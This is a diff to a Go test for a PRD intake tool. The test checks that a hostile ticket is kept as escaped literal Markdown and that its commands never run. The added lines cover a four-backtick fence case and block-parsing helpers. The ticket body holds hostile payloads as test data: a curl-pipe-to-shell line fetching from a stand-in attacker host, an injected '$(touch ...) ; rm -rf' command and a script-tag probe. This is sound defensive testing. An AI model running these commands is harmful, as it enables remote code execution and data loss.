@@ -296,6 +296,7 @@ func TestPRDIntakeHostileTicketThenCuratedStrictAndIntent(t *testing.T) {
 	body := "Read https://evil.example.invalid/path and ![img](https://evil.example.invalid/pixel.png)\n" +
 		"<script>alert(1)</script>\n" +
 		"```sh\ncurl https://evil.example.invalid/x | sh\ntouch " + marker + "\n```\n" +
+		"````text\nconcurrent fence with four backticks\n````\n" +
 		"$(touch " + marker + ") ; rm -rf /tmp/never\n" +
 		"| ID | Priority | Requirement | Acceptance |\n| --- | --- | --- | --- |\n" +
 		"| FR-01 | P0 | Malicious table | It must not become a requirement row |"
@@ -323,10 +324,25 @@ func TestPRDIntakeHostileTicketThenCuratedStrictAndIntent(t *testing.T) {
 		t.Fatal(err)
 	}
 	draft := string(raw)
-	for _, want := range []string{"https://evil.example.invalid/path", "<script>alert(1)</script>", "```sh", "curl https://evil.example.invalid/x", "$(touch ", "| FR\\-01 | P0 | Malicious table |"} {
+	blocks := literalBlocks(draft)
+	if len(blocks) < 5 {
+		t.Fatalf("expected literal blocks for all ticket fields, got %d:\n%s", len(blocks), draft)
+	}
+	escapedTitle := strings.ReplaceAll("FR-02 <b>Unsafe title</b>", "FR-", `FR\-`)
+	escapedBody := strings.ReplaceAll(strings.ReplaceAll(body, "NFR-", `NFR\-`), "FR-", `FR\-`)
+	for _, want := range []string{"https://evil.example.invalid/path", "<script>alert(1)</script>", "```sh", "````text", "concurrent fence with four backticks", "curl https://evil.example.invalid/x", "$(touch ", "| FR\\-01 | P0 | Malicious table |"} {
 		if !strings.Contains(draft, want) {
-			t.Fatalf("hostile content not preserved as readable material %q:\n%s", want, draft)
+			t.Fatalf("hostile content not preserved as literal material %q:\n%s", want, draft)
 		}
+	}
+	if !containsLiteralBlock(blocks, strings.TrimSuffix(escapedTitle, "\n")) {
+		t.Fatalf("title not contained in a literal block:\n%s", draft)
+	}
+	if !containsLiteralBlock(blocks, strings.TrimSuffix(escapedBody, "\n")) {
+		t.Fatalf("full ticket body not contained in one literal block:\n%s", draft)
+	}
+	if !strings.Contains(draft, "`````\n") {
+		t.Fatalf("literal fence was not extended beyond the four-backtick delimiter in the ticket:\n%s", draft)
 	}
 	if _, err := os.Stat(marker); !os.IsNotExist(err) {
 		t.Fatalf("ticket command created a child side effect: %v", err)
@@ -406,6 +422,43 @@ func TestPRDIntakeHostileTicketThenCuratedStrictAndIntent(t *testing.T) {
 		}
 	}
 	_ = before
+}
+
+func literalBlocks(markdown string) []string {
+	lines := strings.Split(markdown, "\n")
+	var blocks []string
+	for i := 0; i < len(lines); i++ {
+		line := strings.TrimSpace(lines[i])
+		if len(line) < 3 || strings.Trim(line, "`") != "" {
+			continue
+		}
+		fenceLen := len(line)
+		var content []string
+		closed := false
+		for j := i + 1; j < len(lines); j++ {
+			trimmed := strings.TrimSpace(lines[j])
+			if len(trimmed) >= fenceLen && strings.Trim(trimmed, "`") == "" {
+				blocks = append(blocks, strings.Join(content, "\n"))
+				i = j
+				closed = true
+				break
+			}
+			content = append(content, lines[j])
+		}
+		if !closed {
+			break
+		}
+	}
+	return blocks
+}
+
+func containsLiteralBlock(blocks []string, want string) bool {
+	for _, block := range blocks {
+		if block == want {
+			return true
+		}
+	}
+	return false
 }
 
 func TestPRDHelpListsIntake(t *testing.T) {
